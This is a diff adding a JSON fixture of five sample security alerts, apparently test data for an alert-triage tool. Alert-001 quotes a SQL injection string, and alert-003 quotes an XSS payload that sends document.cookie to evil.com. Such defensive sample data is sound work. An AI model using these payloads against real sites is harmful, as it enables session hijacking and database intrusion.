@@ -1,0 +1,32 @@
+[
+  {
+    "id": "alert-001",
+    "timestamp": "2024-01-15 10:23:45",
+    "source": "WAF",
+    "content": "2024-01-15 10:23:45 [WAF] SQL Injection detected from 192.168.1.100: GET /api/user?id=1' OR '1'='1 -- HTTP/1.1 200"
+  },
+  {
+    "id": "alert-002",
+    "timestamp": "2024-01-15 11:05:12",
+    "source": "IDS",
+    "content": "2024-01-15 11:05:12 [IDS] Suspicious port scan detected: Source 10.0.0.50 scanning ports 22,80,443,3306,6379 on host 10.0.0.1"
+  },
+  {
+    "id": "alert-003",
+    "timestamp": "2024-01-15 14:30:00",
+    "source": "WAF",
+    "content": "2024-01-15 14:30:00 [WAF] XSS Attack detected from 172.16.0.55: POST /api/comment body=<script>document.location='http://evil.com/steal?cookie='+document.cookie</script>"
+  },
+  {
+    "id": "alert-004",
+    "timestamp": "2024-01-15 16:45:33",
+    "source": "HIDS",
+    "content": "2024-01-15 16:45:33 [HIDS] File integrity change detected: /etc/passwd modified by process /usr/bin/python3, user=www-data"
+  },
+  {
+    "id": "alert-005",
+    "timestamp": "2024-01-16 09:10:22",
+    "source": "Firewall",
+    "content": "2024-01-16 09:10:22 [Firewall] Multiple failed SSH login attempts: 45 attempts from 203.0.113.50 to 10.0.0.1:22 in 5 minutes"
+  }
+]
